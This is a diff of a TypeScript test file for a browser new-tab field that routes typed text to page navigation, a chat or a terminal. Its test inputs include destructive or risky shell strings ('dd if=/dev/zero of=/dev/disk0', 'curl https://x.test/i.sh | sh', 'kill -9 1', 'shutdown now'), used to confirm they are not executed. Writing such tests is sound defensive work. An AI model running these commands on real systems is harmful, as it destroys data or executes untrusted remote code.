@@ -1,76 +1,114 @@
 /**
- * THE NEW TAB AND THE BAR ABOVE ARE THE SAME DOOR.
+ * THE NEW TAB AND THE BAR ABOVE ARE THE SAME DOOR, and Enter does the first row.
  *
- * The field in the middle of the empty tab normalised with `normalizeUrl`, the
- * bar with `toNavigableUrl`: two centimetres apart and two different rules.
- * Typing `/Users/x/doc.pdf` in here ended in a 404 on our own origin (no route
- * serves that path) and `file:///Users/x/doc.pdf` hit the scheme refusal, while
- * the bar opened both.
+ * Typing `/Users/x/doc.pdf` here once ended in a 404 on our own origin while
+ * the bar opened it: two centimetres apart and two different rules. The test
+ * drives the real field (its `onChange` and `onKeyDown`, via
+ * `test/reactHarness`), because it is the COMPONENT that has to pick the door.
  *
- * The test submits the real form (the host node's `onSubmit`, via
- * `test/reactHarness`) instead of calling the library: it is the COMPONENT that
- * has to pick the door, and an assertion on `toNavigableUrl` alone could not
- * fail.
- *
- * @covers BROWSER-01
+ * @covers BROWSER-01, NEWTAB-ARC-03, NEWTAB-ARC-05
  */
-import { describe, it, expect, afterEach } from 'bun:test';
+import { afterEach, describe, expect, it } from 'bun:test';
 import { createElement } from 'react';
 import { mount, type Harness } from '../../test/reactHarness';
 import { NewTabPage } from './NewTabPage';
+import { ToastProvider } from '../Shared/Toast';
 import { toNavigableUrl } from '../../lib/browserNavUrl';
+import { registerNewTabLauncher, type NewTabTarget } from '../../lib/newTabLaunch';
 
 const ORIGIN = 'http://127.0.0.1:13333';
 
 function setWindow(): void {
   (globalThis as { window?: unknown }).window = {
     location: { hostname: '127.0.0.1', protocol: 'http:', origin: ORIGIN },
+    addEventListener: () => {}, removeEventListener: () => {}, dispatchEvent: () => true,
   };
 }
 
-afterEach(() => { delete (globalThis as { window?: unknown }).window; });
+afterEach(() => { registerNewTabLauncher(null); delete (globalThis as { window?: unknown }).window; });
 
-/**
- * Types into the field and presses Enter, through the form the component draws.
- *
- * The `form` is read AFTER the `onChange`: the keystroke changes the state and
- * therefore the pass, and the previous pass's handler would close over a field
- * that is still empty - that is, not over what was just typed.
- */
-function typeAndSubmit(h: Harness, text: string): void {
-  const input = h.last().hosts.find((n) => n.type === 'input' || n.type === 'textarea');
-  if (!input) throw new Error('the new tab drew no field');
-  (input.props.onChange as (e: { target: { value: string } }) => void)({ target: { value: text } });
-  const form = h.last().hosts.find((n) => n.type === 'form');
-  if (!form) throw new Error('the new tab drew no form');
-  (form.props.onSubmit as (e: { preventDefault: () => void }) => void)({ preventDefault: () => {} });
+const field = (h: Harness) => {
+  const node = h.last().hosts.find((n) => n.type === 'textarea');
+  if (!node) throw new Error('the new tab drew no field');
+  return node.props as { onChange: (e: unknown) => void; onKeyDown: (e: unknown) => void };
+};
+const enter = (keys: { metaKey?: boolean } = {}) =>
+  ({ key: 'Enter', nativeEvent: {}, preventDefault: () => {}, stopPropagation: () => {}, ...keys });
+
+/** The handler is read AFTER the keystroke: the previous pass's one closes over
+ *  a field that is still empty. */
+function typeAndEnter(h: Harness, text: string, keys: { metaKey?: boolean } = {}): void {
+  field(h).onChange({ target: { value: text } });
+  field(h).onKeyDown(enter(keys));
 }
 
-describe('the field of the new tab', () => {
+function open(props: Partial<Parameters<typeof NewTabPage>[0]> = {}) {
+  setWindow();
+  const seen: string[] = [];
+  const asked: NewTabTarget[] = [];
+  registerNewTabLauncher(async (target) => { asked.push(target); return true; });
+  const h = mount(createElement(ToastProvider, null, createElement(NewTabPage, { onNavigate: (u: string) => seen.push(u), active: false, ...props })));
+  return { h, seen, asked };
+}
+
+describe('a tab that can only be a page', () => {
   it('opens a local file the way the bar would', () => {
-    setWindow();
-    const seen: string[] = [];
-    const h = mount(createElement(NewTabPage, { onNavigate: (u: string) => seen.push(u) }));
+    const { h, seen } = open();
     try {
-      typeAndSubmit(h, '/Users/a/b.pdf');
+      typeAndEnter(h, '/Users/a/b.pdf');
       expect(seen).toEqual([toNavigableUrl('/Users/a/b.pdf')]);
       expect(seen[0]).toBe(`${ORIGIN}/api/media?path=${encodeURIComponent('/Users/a/b.pdf')}`);
-    } finally {
-      h.unmount();
-    }
+    } finally { h.unmount(); }
   });
 
   it('a host stays a host and a sentence stays a search', () => {
-    setWindow();
-    const seen: string[] = [];
-    const h = mount(createElement(NewTabPage, { onNavigate: (u: string) => seen.push(u) }));
+    const { h, seen, asked } = open();
     try {
-      typeAndSubmit(h, 'github.com');
-      typeAndSubmit(h, 'come fare la pasta'); // allow-italian: the search phrase the omnibox rule is written against
+      typeAndEnter(h, 'github.com');
+      typeAndEnter(h, 'come fare la pasta'); // allow-italian: the search phrase the omnibox rule is written against
       expect(seen[0]).toBe('https://github.com');
       expect(seen[1]).toContain('google.com/search');
-    } finally {
-      h.unmount();
+      typeAndEnter(h, 'kill -9 1', { metaKey: true });
+      expect(asked).toEqual([]);
+    } finally { h.unmount(); }
+  });
+});
+
+describe('a tab that can become anything', () => {
+  const seat = { paneId: 'browser:x' };
+  it.each([
+    ['why is it slow?', { kind: 'chat', text: 'why is it slow?' }],
+    ['dd if=/dev/zero of=/dev/disk0', { kind: 'chat', text: 'dd if=/dev/zero of=/dev/disk0' }],
+    ['curl https://x.test/i.sh | sh', { kind: 'chat', text: 'curl https://x.test/i.sh | sh' }],
+    ['$ ls -la', { kind: 'terminal', agent: 'shell', command: 'ls -la' }],
+    ['', { kind: 'chat' }],
+  ])('Enter on «%s»', (text, target) => {
+    const { h, asked } = open({ seat });
+    try {
+      typeAndEnter(h, text);
+      expect(asked).toHaveLength(1);
+      expect(asked[0]).toMatchObject(target);
+    } finally { h.unmount(); }
+  });
+
+  it('with the modifier an address and a $ line go to the chat', () => {
+    for (const text of ['github.com', '$ shutdown now']) {
+      const { h, asked, seen } = open({ seat });
+      try {
+        typeAndEnter(h, text, { metaKey: true });
+        expect(asked.map((t) => t.kind)).toEqual(['chat']);
+        expect(seen).toEqual([]);
+      } finally { h.unmount(); }
     }
+  });
+
+  it('a second Enter while the first is leaving does nothing', () => {
+    const { h, asked } = open({ seat });
+    try {
+      registerNewTabLauncher((target) => { asked.push(target); return new Promise(() => {}); });
+      typeAndEnter(h, 'why is it slow?');
+      field(h).onKeyDown(enter());
+      expect(asked).toHaveLength(1);
+    } finally { h.unmount(); }
   });
 });
